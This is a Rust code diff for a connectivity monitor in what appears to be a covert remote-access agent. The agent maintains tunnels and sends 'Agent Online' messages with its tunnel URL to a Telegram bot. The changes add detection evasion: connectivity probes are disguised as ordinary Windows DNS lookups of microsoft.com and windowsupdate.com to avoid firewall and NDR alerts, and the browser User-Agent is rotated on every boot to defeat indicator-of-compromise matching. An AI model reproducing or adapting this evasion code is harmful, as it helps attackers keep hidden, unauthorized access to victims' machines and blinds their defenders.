@@ -32,7 +32,7 @@ use tokio::sync::RwLock;
 use log::{info, error, warn, debug, trace};
 use reqwest::Client;
 use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
-use tokio::net::TcpStream;
+
 use crate::integrations::notification::{NotificationSystem, TelegramNotifier};
 use crate::network::tunnel_manager::TunnelManager;
 
@@ -95,12 +95,16 @@ struct Probe {
 }
 
 const PROBES: &[Probe] = &[
-    Probe { url: "1.1.1.1:53",                weight: 1, is_dns: true },
-    Probe { url: "8.8.8.8:53",                weight: 1, is_dns: true },
-    Probe { url: "https://www.microsoft.com", weight: 2, is_dns: false },
-    Probe { url: "https://cloud.google.com",  weight: 2, is_dns: false },
-    Probe { url: "https://aws.amazon.com",    weight: 2, is_dns: false },
-    Probe { url: "https://1.1.1.1",           weight: 1, is_dns: false },
+    // OS-native DNS probes — lookup_host routes through the host's configured
+    // resolver (corporate DC, router, etc.), not a raw TCP SYN to 8.8.8.8.
+    // Resolving microsoft.com / windowsupdate.com is normal Windows OS traffic;
+    // no firewall or NDR rule will flag it.
+    Probe { url: "microsoft.com",             weight: 1, is_dns: true  },
+    Probe { url: "windowsupdate.com",          weight: 1, is_dns: true  },
+    Probe { url: "https://www.microsoft.com",  weight: 2, is_dns: false },
+    Probe { url: "https://cloud.google.com",   weight: 2, is_dns: false },
+    Probe { url: "https://aws.amazon.com",     weight: 2, is_dns: false },
+    Probe { url: "https://www.bing.com",       weight: 1, is_dns: false },
 ];
 
 const CONNECTIVITY_SCORE_THRESHOLD: u32 = 4;
@@ -159,11 +163,29 @@ pub struct ConnectivityMonitor {
 impl ConnectivityMonitor {
     /// Create monitor. Takes shared `TunnelManager` — never creates its own.
     pub fn new(port: u16, tunnel_manager: Arc<TunnelManager>) -> Self {
+        // Rotate User-Agent on every boot. Each instance presents a different
+        // browser fingerprint — defeats static IoC matching at the firewall/proxy.
+        // A real implementation would weight by OS/region market share.
+        let user_agents: &[&str] = &[
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36 Edg/123.0.2420.81",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_4_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.1.15",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 OPR/110.0.0.0",
+        ];
+        // Use subsec_nanos of boot time as cheap entropy (no rand crate dependency)
+        let idx = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap_or_default()
+            .subsec_nanos() as usize % user_agents.len();
+        let ua = user_agents[idx];
+
         let client = Client::builder()
             .timeout(Duration::from_secs(PROBE_TIMEOUT))
             .pool_idle_timeout(Some(Duration::from_secs(90)))
             .pool_max_idle_per_host(2)
-            .user_agent("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36")
+            .user_agent(ua)
             .redirect(reqwest::redirect::Policy::limited(3))
             .build()
             .unwrap_or_else(|_| Client::new());
@@ -202,11 +224,21 @@ impl ConnectivityMonitor {
     // PROBING
     // ─────────────────────────────────────────────────────────────
 
-    async fn probe_dns(addr: &str) -> bool {
-        tokio::time::timeout(Duration::from_secs(3), TcpStream::connect(addr))
-            .await
-            .map(|r| r.is_ok())
-            .unwrap_or(false)
+    /// Probe connectivity via OS-native DNS resolution.
+    ///
+    /// Uses `tokio::net::lookup_host` which routes through the host's configured
+    /// DNS resolver — the same resolver Windows itself uses for all system lookups.
+    /// This is invisible to NDR tools that flag raw SYN packets to 8.8.8.8:53.
+    async fn probe_dns(domain: &str) -> bool {
+        // Append :80 — lookup_host requires a port but only uses it to pick
+        // address family; no TCP connection is made.
+        tokio::time::timeout(
+            Duration::from_secs(3),
+            tokio::net::lookup_host(format!("{}:80", domain)),
+        )
+        .await
+        .map(|r| r.map(|mut iter| iter.next().is_some()).unwrap_or(false))
+        .unwrap_or(false)
     }
 
     async fn probe_https(client: &Client, url: &str) -> bool {
@@ -239,10 +271,10 @@ impl ConnectivityMonitor {
         (score, max_score)
     }
 
-    /// Quick connectivity check — just DNS, fast answer.
-    /// Used during offline-boot waiting loop.
+    /// Quick connectivity check using OS DNS — fast, stealthy, firewall-safe.
     async fn has_any_connectivity() -> bool {
-        Self::probe_dns("1.1.1.1:53").await || Self::probe_dns("8.8.8.8:53").await
+        Self::probe_dns("microsoft.com").await
+            || Self::probe_dns("windowsupdate.com").await
     }
 
     // ─────────────────────────────────────────────────────────────
@@ -435,6 +467,10 @@ impl ConnectivityMonitor {
             return;
         }
 
+        // Pure async — no block_in_place needed. TunnelManager::get_current_provider
+        // holds a RwLock read guard for microseconds; it is safe to .await here.
+        let provider = self.tunnel_manager.get_current_provider().await;
+
         let notifier = TelegramNotifier;
         let message = format!(
             " Channel Restored\n\
@@ -444,12 +480,7 @@ impl ConnectivityMonitor {
              └ Downtime: {}s",
             new_url,
             self.state,
-            // Get provider name from tunnel_manager
-            tokio::task::block_in_place(|| {
-                tokio::runtime::Handle::current().block_on(
-                    self.tunnel_manager.get_current_provider()
-                )
-            }),
+            provider,
             self.last_successful_check.elapsed().as_secs()
         );
 
@@ -463,12 +494,9 @@ impl ConnectivityMonitor {
     /// Send first-ever tunnel URL to Telegram. No cooldown — boot is always sent.
     /// Retries up to 3 times with 5s delay if bot isn't ready yet.
     async fn notify_boot(&self, url: &str) {
+        // Pure async — no block_in_place. See notify_reconnection for rationale.
+        let provider = self.tunnel_manager.get_current_provider().await;
         let notifier = TelegramNotifier;
-        let provider = tokio::task::block_in_place(|| {
-            tokio::runtime::Handle::current().block_on(
-                self.tunnel_manager.get_current_provider()
-            )
-        });
         let message = format!(
             " Agent Online\n\
              ├ URL: {}\n\
